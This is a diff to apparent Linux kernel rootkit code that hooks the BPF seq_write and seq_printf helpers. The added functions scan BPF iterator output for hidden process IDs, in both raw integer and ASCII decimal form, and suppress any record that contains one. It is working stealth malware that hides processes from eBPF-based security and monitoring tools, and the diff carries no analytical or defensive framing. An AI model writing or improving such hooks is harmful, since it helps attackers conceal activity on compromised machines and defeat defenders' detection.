@@ -852,18 +852,68 @@ passthrough:
     return orig_bpf_iter_run_prog(prog, ctx);
 }
 
+#define NCH_BPF_SEQ_SCAN_MAX 4096
+static notrace bool nch_bpf_seq_hidden_u32(const void *data, u32 len)
+{
+    const u32 *pd = (const u32 *)data;
+    u32 words, i;
+
+    if (!data || len < sizeof(u32))
+        return false;
+    words = len / sizeof(u32);
+    if (words > NCH_BPF_SEQ_SCAN_MAX / sizeof(u32))
+        words = NCH_BPF_SEQ_SCAN_MAX / sizeof(u32);
+    for (i = 0; i < words; i++) {
+        u32 v = pd[i];
+        if (v > 1 && v < PID_MAX_VALUE &&
+            should_hide_any_pid_by_int((int)v))
+            return true;
+    }
+    return false;
+}
+
+/* ASCII decimal form: a BPF program can seq_write("pid=1234\\n") without
+ * ever placing the PID as a raw u32 word. Scan decimal runs in the same
+ * bounded prefix and hide when any token matches a hidden PID. */
+static notrace bool nch_bpf_seq_hidden_ascii(const void *data, u32 len)
+{
+    const u8 *p = (const u8 *)data;
+    u32 i = 0, limit = len;
+
+    if (!data || !len)
+        return false;
+    if (limit > NCH_BPF_SEQ_SCAN_MAX)
+        limit = NCH_BPF_SEQ_SCAN_MAX;
+    while (i < limit) {
+        if (p[i] >= '0' && p[i] <= '9') {
+            u32 v = 0;
+            int digits = 0;
+
+            while (i < limit && p[i] >= '0' && p[i] <= '9' &&
+                   digits < 9) {
+                v = v * 10 + (u32)(p[i] - '0');
+                i++;
+                digits++;
+            }
+            if (digits > 0 && v > 1 && v < PID_MAX_VALUE &&
+                should_hide_any_pid_by_int((int)v))
+                return true;
+        } else {
+            i++;
+        }
+    }
+    return false;
+}
+
 static int (*orig_bpf_seq_write)(struct seq_file *seq, const void *data, u32 len) = NULL;
 
 static notrace int hook_bpf_seq_write(struct seq_file *seq, const void *data, u32 len)
 {
-    const u32 *pd; int i;
     if (!orig_bpf_seq_write) return -ENOSYS;
     if (!data || len < sizeof(u32)) goto passthrough;
-    pd = (const u32 *)data;
-    for (i = 0; i < (int)(len / sizeof(u32)) && i < 16; i++) {
-        u32 v = pd[i];
-        if (v > 1 && v < PID_MAX_VALUE && should_hide_any_pid_by_int((int)v)) return 0;
-    }
+    if (nch_bpf_seq_hidden_u32(data, len) ||
+        nch_bpf_seq_hidden_ascii(data, len))
+        return 0;
 passthrough:
     return orig_bpf_seq_write(seq, data, len);
 }
@@ -874,14 +924,11 @@ static int (*orig_bpf_seq_printf)(struct seq_file *m, const char *fmt,
 static notrace int hook_bpf_seq_printf(struct seq_file *m, const char *fmt,
                                         u32 fmt_size, const void *data, u32 data_len)
 {
-    const u32 *pd; int i;
     if (!orig_bpf_seq_printf) return -ENOSYS;
     if (!data || data_len < sizeof(u32)) goto passthrough;
-    pd = (const u32 *)data;
-    for (i = 0; i < (int)(data_len / sizeof(u32)) && i < 16; i++) {
-        u32 v = pd[i];
-        if (v > 1 && v < PID_MAX_VALUE && should_hide_any_pid_by_int((int)v)) return 0;
-    }
+    if (nch_bpf_seq_hidden_u32(data, data_len) ||
+        nch_bpf_seq_hidden_ascii(data, data_len))
+        return 0;
 passthrough:
     return orig_bpf_seq_printf(m, fmt, fmt_size, data, data_len);
 }
